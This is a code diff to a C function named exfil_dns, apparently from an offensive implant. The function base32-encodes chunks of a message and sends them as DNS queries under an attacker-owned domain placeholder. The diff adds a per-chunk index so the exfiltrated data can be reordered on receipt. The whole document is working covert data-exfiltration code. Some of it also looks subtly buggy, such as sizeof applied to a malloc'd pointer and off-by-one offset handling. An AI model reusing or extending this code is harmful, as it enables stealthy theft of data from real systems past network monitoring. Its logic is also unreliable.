@@ -207,6 +207,8 @@ void base32_encode(const unsigned char *plain, size_t len, unsigned char *coded)
 
 void exfil_dns(char *message){
     char *parent_domain = ".{{ownedDomain}}"; // Change this
+    const char *TABLE = "0123456789abcdef";
+    uint8_t index = 0;
 
     char *buffer = malloc((46-strlen(parent_domain))*3/5); // Base32 will expand the string by 5/3 times.
     if(!buffer){ return; } // buffer fails to be created.
@@ -216,17 +218,20 @@ void exfil_dns(char *message){
     size_t offset = 0;
 
     while (offset < message_len) {
-        size_t remaining = message_len - offset;
+        size_t remaining = message_len - offset + 1;
         size_t chunk_size = 0;
         if(remaining > sizeof(buffer)){
             chunk_size = sizeof(buffer);
         }else{
-            chunk_size = remaining;          
+            chunk_size = remaining;
         }
+        // Chunk size -1 to add the index (To fix out of order UDP packets)
+        chunk_size -= 1;
 
-        memcpy(buffer, message + offset, chunk_size);
+        memcpy(buffer, &TABLE[index & 0xF], 1); // First char is index
+        memcpy(buffer+1, message + offset, chunk_size);
         base32_encode(buffer, sizeof(buffer) ,result);
-        offset += sizeof(buffer);
+        offset += sizeof(buffer) - 1;
         
         int encodedlen = strlen(result);
         strncpy(result+encodedlen, parent_domain, strlen(parent_domain));
@@ -236,7 +241,7 @@ void exfil_dns(char *message){
         memset(buffer, 0, sizeof(buffer)); // reset buffer
         memset(result, 0, sizeof(result));
 
-        
+        index += 1;
     }     
 
     free(buffer);
